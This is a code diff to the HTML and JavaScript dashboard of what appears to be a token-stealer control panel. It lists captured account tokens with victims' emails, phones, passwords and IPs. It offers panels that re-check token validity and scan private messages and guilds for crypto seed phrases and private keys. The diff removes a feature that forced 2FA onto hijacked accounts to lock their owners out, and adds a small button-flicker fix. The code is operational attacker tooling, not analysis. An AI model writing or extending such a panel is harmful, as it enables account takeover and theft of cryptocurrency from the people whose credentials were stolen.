@@ -1021,11 +1021,6 @@ word-break:break-all}
 <p>Verify which tokens are still valid</p>
 <button class="action-btn blue" onclick="openPanel('recheck')">Open</button>
 </div>
-<div class="action-card" id="card-lock_2fa">
-<h4>&#128274; Lock All 2FA</h4>
-<p>Enable 2FA on all tokens</p>
-<button class="action-btn yellow" onclick="openPanel('lock_2fa')">Open</button>
-</div>
 <div class="action-card" id="card-scan_messages">
 <h4>&#128270; Scan Messages</h4>
 <p>Scan DMs &amp; guilds for seed phrases</p>
@@ -1123,21 +1118,11 @@ function renderTokenCard(t, showToken){
     if(t.phone && t.phone!=='N/A') badges += '<span class="badge phone">Phone</span>';
     var details = '';
     var fields = [['Email','email'],['Phone','phone'],['Password','password'],
-        ['IP','ip'],['Guilds','guilds_count'],['Friends','friend_count']];
+        ['IP','ip'],['Friends','friend_count']];
     for(var i=0;i<fields.length;i++){
         var lbl=fields[i][0], key=fields[i][1], val=t[key];
         if(val && val!=='N/A' && val!=='?' && val!==0)
             details += '<div class="lbl">'+esc(lbl)+'</div><div class="val">'+esc(val)+'</div>';
-    }
-    if(t.captured_at){
-        try{
-            var dt=new Date(t.captured_at);
-            if(!isNaN(dt.getTime())){
-                var mo=['Jan','Feb','Mar','Apr','May','Jun','Jul','Aug','Sep','Oct','Nov','Dec'];
-                details+='<div class="lbl">Captured</div><div class="val">'+mo[dt.getMonth()]+' '+dt.getDate()+', '+
-                    ('0'+dt.getHours()).slice(-2)+':'+('0'+dt.getMinutes()).slice(-2)+'</div>';
-            }
-        }catch(e){}
     }
     var tokenDisplay = showToken ? esc(t.token||'?') : '\\u2022\\u2022\\u2022\\u2022\\u2022\\u2022\\u2022\\u2022';
     return '<div class="token-card">'+
@@ -1329,13 +1314,6 @@ var PANEL_DEFS = {
         stats: [['valid','Still Valid','#22c55e'],['dead','Dead','#ef4444'],['errors','Errors','#eab308']],
         getParams: function(){ return {}; }
     },
-    lock_2fa: {
-        title: '\\ud83d\\udd12 Lock All 2FA',
-        desc: 'Enable TOTP 2FA on tokens with passwords',
-        config: function(){ return '<div class="ap-row"><span class="ap-hint">Only tokens with passwords and without existing 2FA will be processed</span></div>'; },
-        stats: [['locked','Locked','#22c55e'],['failed','Failed','#ef4444'],['skipped','Skipped','#eab308']],
-        getParams: function(){ return {}; }
-    },
     scan_messages: {
         title: '\\ud83d\\udd0d Scan Messages',
         desc: 'Scan DMs & guilds for seed phrases & private keys',
@@ -1423,8 +1401,8 @@ function startLogPoll(action){
                 var el = document.getElementById('apstat-'+action+'-'+k);
                 if(el) el.textContent = stats[k];
             }
-            // Update button states
-            if(j.running !== undefined){
+            // Update button states (skip if recently started to prevent flicker)
+            if(j.running !== undefined && !(_actionLock[action] && Date.now() < _actionLock[action])){
                 var startBtn = document.getElementById('apstart-'+action);
                 var stopBtn = document.getElementById('apstop-'+action);
                 if(j.running){
@@ -1449,6 +1427,7 @@ function startLogPoll(action){
     poll();
 }
 
+var _actionLock = {};
 function startAction(action){
     var def = PANEL_DEFS[action];
     if(!def) return;
@@ -1465,9 +1444,12 @@ function startAction(action){
     }
     document.getElementById('apstart-'+action).disabled = true;
     document.getElementById('apstop-'+action).disabled = false;
+    // Lock button states for 2s so poll doesn't flicker
+    _actionLock[action] = Date.now() + 2000;
     fetch('/'+IDENT+'/action',{method:'POST',headers:{'Content-Type':'application/json'},
         body:JSON.stringify(params)}).then(function(r){return r.json()}).then(function(j){
         if(j.error){
+            _actionLock[action] = 0;
             var c2 = document.getElementById('apconsole-'+action);
             if(c2){ c2.innerHTML += '<div><span class="c-red">Error: '+esc(j.error)+'</span></div>'; }
             document.getElementById('apstart-'+action).disabled = false;
@@ -1477,6 +1459,7 @@ function startAction(action){
 }
 
 function stopAction(action){
+    _actionLock[action] = Date.now() + 2000;
     fetch('/'+IDENT+'/action',{method:'POST',headers:{'Content-Type':'application/json'},
         body:JSON.stringify({action:'stop',target:action})}).then(function(r){return r.json()});
     document.getElementById('apstop-'+action).disabled = true;
